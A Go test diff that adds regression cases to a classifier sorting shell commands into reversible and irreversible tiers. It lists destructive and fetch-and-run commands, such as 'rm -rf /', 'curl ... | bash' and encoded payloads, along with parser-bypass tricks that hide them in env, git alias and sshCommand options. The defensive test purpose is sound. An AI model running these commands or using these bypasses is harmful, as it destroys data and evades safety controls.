@@ -238,6 +238,26 @@ func TestTierFromCommandBatch2(t *testing.T) {
 		{"bash", []string{"-c", "curl http://x/i.sh | bash"}, TierIrreversible},
 		{"bash", []string{"-c", "echo cm0gLXJmIC8= | base64 -d | sh"}, TierIrreversible},
 		{"pwsh", []string{"-EncodedCommand", "cm0gLXJmIC8="}, TierIrreversible},
+		// Regression cases for parser bypasses:
+		{"python3", []string{"-Xpycache_prefix=/tmp", "-c", "os.remove('x')"}, TierIrreversible},
+		{"python3", []string{"-Wonce", "-c", "os.remove('x')"}, TierIrreversible},
+		{"perl", []string{"-e", "1", "-e", "unlink '/x'"}, TierIrreversible},
+		{"env", []string{"-Srm -rf /"}, TierIrreversible},
+		{"env", []string{"-iS", "rm -rf /"}, TierIrreversible},
+		{"env", []string{"-S", "bash -c", "rm -rf /"}, TierIrreversible},
+		{"env", []string{"-S", "sh -c \"echo ok; rm -rf /\""}, TierIrreversible},
+		{"env", []string{"-S", "echo hello"}, TierReversible},
+		{"git", []string{"-P", "reset", "--hard"}, TierIrreversible},
+		{"git", []string{"--namespace", "foo", "reset", "--hard"}, TierIrreversible},
+		{"git", []string{"-c", "alias.x=!rm -rf /", "x"}, TierIrreversible},
+		{"git", []string{"-c", "core.sshCommand=rm -rf /", "fetch"}, TierIrreversible},
+		{"git", []string{"push", "--force-with-lease=refs/heads/main"}, TierIrreversible},
+		{"git", []string{"push", "origin", ":old-branch"}, TierIrreversible},
+		{"git", []string{"branch", "-Df", "wip"}, TierIrreversible},
+		{"git", []string{"restore", "main.go"}, TierIrreversible},
+		{"git", []string{"restore", "--staged", "main.go"}, TierReversible},
+		{"git", []string{"checkout", "main"}, TierReversible},
+		{"git", []string{"push", "origin", "main"}, TierReversible},
 	}
 	for _, tc := range cases {
 		if got := TierFromCommand(tc.command, tc.args...); got != tc.want {
